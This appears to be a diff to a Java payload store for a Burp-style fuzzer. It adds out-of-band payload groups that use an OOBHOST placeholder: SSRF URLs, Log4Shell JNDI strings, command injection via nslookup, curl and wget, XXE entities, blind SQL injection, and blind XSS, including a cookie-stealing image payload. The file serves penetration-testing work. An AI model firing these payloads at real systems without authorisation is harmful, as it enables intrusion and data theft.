@@ -15,6 +15,8 @@ public final class PayloadStore {
 
     private final Map<String, Set<String>> groups = new LinkedHashMap<>();
     private final Map<String, Boolean> enabled = new LinkedHashMap<>();
+    /** Names of OOB (Collaborator) groups — kept out of normal fuzzing, shown separately. */
+    private final Set<String> oobNames = new LinkedHashSet<>();
 
     /**
      * Full payload taxonomy (FuzzDB + SecLists + PayloadsAllTheThings + HandleSessionMax).
@@ -222,15 +224,52 @@ public final class PayloadStore {
                 " 000000", "000000 ", "+000000", "0x0",
                 "999999999999", "00000000000000000000"));
 
+        // ----- OOB presets (Burp Collaborator): every payload embeds the OOBHOST placeholder,
+        // replaced by a unique collaborator domain at fuzz time. Shown in a separate OOB section.
+        s.addOobGroup("OOB · SSRF", List.of(
+                "http://OOBHOST/", "//OOBHOST/", "https://OOBHOST/", "http://OOBHOST",
+                "gopher://OOBHOST/", "dict://OOBHOST/", "ftp://OOBHOST/"));
+        s.addOobGroup("OOB · Log4Shell / JNDI", List.of(
+                "${jndi:ldap://OOBHOST/a}", "${jndi:dns://OOBHOST/a}", "${jndi:rmi://OOBHOST/a}",
+                "${${lower:j}ndi:ldap://OOBHOST/a}", "${jndi:ldap://OOBHOST}"));
+        s.addOobGroup("OOB · Command Injection", List.of(
+                ";nslookup OOBHOST;", "|nslookup OOBHOST", "$(nslookup OOBHOST)", "`nslookup OOBHOST`",
+                ";curl http://OOBHOST;", "|curl http://OOBHOST", "; wget http://OOBHOST",
+                "& ping -n 1 OOBHOST", "; ping -c 1 OOBHOST"));
+        s.addOobGroup("OOB · XXE", List.of(
+                "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"http://OOBHOST/\">]><r>&x;</r>",
+                "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % p SYSTEM \"http://OOBHOST/x.dtd\"> %p;]><r/>"));
+        s.addOobGroup("OOB · Blind SQLi", List.of(
+                "'; EXEC master..xp_dirtree '\\\\OOBHOST\\a';-- -",
+                "' UNION SELECT LOAD_FILE('\\\\OOBHOST\\a')-- -",
+                "' UNION SELECT UTL_HTTP.request('http://OOBHOST') FROM dual-- -",
+                "' UNION SELECT UTL_INADDR.get_host_address('OOBHOST') FROM dual-- -",
+                "'; COPY (SELECT 1) TO PROGRAM 'nslookup OOBHOST';-- -"));
+        s.addOobGroup("OOB · Blind XSS", List.of(
+                "\"><script src=//OOBHOST></script>", "<script src=//OOBHOST></script>",
+                "<img src=//OOBHOST>", "\"><img src=x onerror=this.src='//OOBHOST/'+document.cookie>",
+                "javascript:fetch('//OOBHOST')"));
+
         s.groups.keySet().forEach(name -> s.enabled.put(name, false));
         s.enabled.put("Special chars", true);
         s.enabled.put("SQL Injection", true);
+        s.oobNames.forEach(n -> s.enabled.put(n, true));   // OOB presets on by default (only fire when OOB toggle is on)
         return s;
     }
 
     public void addGroup(String name, List<String> payloads) {
         groups.put(name, new LinkedHashSet<>(payloads));
         enabled.put(name, true);
+    }
+
+    /** Add an OOB (Collaborator) group — payloads contain the OOBHOST placeholder. */
+    public void addOobGroup(String name, List<String> templates) {
+        addGroup(name, templates);
+        oobNames.add(name);
+    }
+
+    public boolean isOobGroup(String name) {
+        return oobNames.contains(name);
     }
 
     public void setGroupEnabled(String name, boolean on) {
@@ -269,18 +308,41 @@ public final class PayloadStore {
         enabled.remove(name);
     }
 
-    /** All payloads of enabled groups, de-duplicated, in order. */
+    /** All payloads of enabled NORMAL (non-OOB) groups, de-duplicated, in order. */
     public List<String> activePayloads() {
         Set<String> out = new LinkedHashSet<>();
         for (Map.Entry<String, Set<String>> e : groups.entrySet()) {
-            if (isGroupEnabled(e.getKey())) {
+            if (!isOobGroup(e.getKey()) && isGroupEnabled(e.getKey())) {
                 out.addAll(e.getValue());
             }
         }
         return new ArrayList<>(out);
     }
 
+    /** Templates (with OOBHOST) of enabled OOB groups, de-duplicated, in order. */
+    public List<String> activeOobTemplates() {
+        Set<String> out = new LinkedHashSet<>();
+        for (String name : oobNames) {
+            if (isGroupEnabled(name)) {
+                out.addAll(groups.get(name));
+            }
+        }
+        return new ArrayList<>(out);
+    }
+
+    /** Normal (non-OOB) group names. */
     public List<String> groupNames() {
-        return new ArrayList<>(groups.keySet());
+        List<String> out = new ArrayList<>();
+        for (String name : groups.keySet()) {
+            if (!isOobGroup(name)) {
+                out.add(name);
+            }
+        }
+        return out;
+    }
+
+    /** OOB (Collaborator) group names. */
+    public List<String> oobGroupNames() {
+        return new ArrayList<>(oobNames);
     }
 }
